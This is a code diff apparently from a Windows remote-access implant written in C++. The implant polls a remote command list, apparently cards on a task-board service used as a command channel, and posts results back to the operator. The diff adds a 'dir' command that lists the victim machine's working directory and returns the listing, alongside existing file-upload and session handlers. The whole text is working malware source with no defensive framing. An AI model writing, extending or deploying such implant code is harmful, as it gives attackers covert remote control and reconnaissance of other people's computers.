@@ -14,6 +14,8 @@
 #include <atomic>
 #include <ctime>
 #include <windows.h>
+#include <filesystem>
+#include <sstream>
 
 std::atomic<int> g_commandPollIntervalSecs{10};
 
@@ -113,6 +115,28 @@ static void HandleUpload(const std::string& stagingCardId, const std::string& re
     std::cout << "[+] Inbound file saved: " << localPath << std::endl;
 }
 
+namespace fs = std::filesystem;
+
+static void HandleDir(const std::string& dir, const std::string& resListId) {
+    std::ostringstream output;
+
+    try {
+        fs::path cwd = fs::current_path();
+        
+        // Streaming a fs::path directly wraps it in quotation marks
+        output << "Current working directory: " << cwd << "\n\nContents:\n";
+
+        for (const auto& entry : fs::directory_iterator(cwd)) {
+            std::string type = entry.is_directory() ? "[DIR] " : "[FILE] ";
+            output << type << entry.path().filename().string() << '\n';
+        }
+    } catch (const fs::filesystem_error& e) {
+        output << "Error: " << e.what() << '\n';
+    }
+
+    PostResults("dir " + dir, output.str(), resListId);
+}
+
 static void CommandPollingLoop(const std::string& cmdListId, const std::string& resListId) {
     std::cout << "[Thread] Command polling started.\n";
     while (true) {
@@ -166,6 +190,10 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
             }
             else if (command.rfind("upload ", 0) == 0) {
                 HandleUpload(command.substr(7), resListId);
+                DeleteCommandCard(cmdId);
+            }
+            else if (command.rfind("dir", 0) == 0) {
+                HandleDir(command.substr(3), resListId);
                 DeleteCommandCard(cmdId);
             }
             else if (g_sessionActive) {
